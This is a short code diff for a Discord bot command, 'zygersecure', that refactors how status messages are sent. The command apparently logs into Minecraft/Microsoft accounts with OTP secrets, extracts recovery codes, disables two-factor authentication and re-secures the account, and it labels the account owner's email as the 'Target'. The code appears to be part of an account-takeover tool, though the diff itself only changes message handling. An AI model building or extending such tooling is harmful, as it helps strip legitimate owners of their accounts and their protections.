@@ -1,10 +1,9 @@
-const { ActionRowBuilder, ButtonBuilder, ButtonStyle } = require('discord.js');
 const generateotp = require("../../utils/secure/codefromsecret.js");
 const generateuid = require("../../utils/generateuid.js");
 const login = require("../../utils/secure/login.js");
 const { queryParams } = require("../../../db/database.js");
 const mcregex = require("../../utils/utils/mcregex.js");
-const { loadUserSecureSettings, secureViaExtractedRecovery } = require("../../utils/secure/otpRecoveryFlow.js");
+const { loadUserSecureSettings, sendSecureStatusNotice, secureViaExtractedRecovery } = require("../../utils/secure/otpRecoveryFlow.js");
 
 module.exports = {
     name: "zygersecure",
@@ -48,21 +47,12 @@ module.exports = {
             }
 
             const uid = await generateuid();
-            const embed = {
-                title: 'Logged in via 2FA — extracting recovery code, disabling 2FA & re-securing...',
-                color: 0x808080
-            };
-            const components = [
-                new ActionRowBuilder().addComponents(
-                    new ButtonBuilder()
-                        .setCustomId(`status|${uid}`)
-                        .setLabel('⏳ Status')
-                        .setStyle(ButtonStyle.Primary)
-                )
-            ];
-
-            await interaction.editReply({ embeds: [embed], components });
-            await interaction.user.send({ embeds: [embed], components }).catch(() => {});
+            await sendSecureStatusNotice(
+                interaction,
+                uid,
+                'Logged in via 2FA — extracting recovery code, disabling 2FA & re-securing...',
+                `Target: \`${email}\` • UID: \`${uid}\``
+            );
 
             await secureViaExtractedRecovery({
                 client,
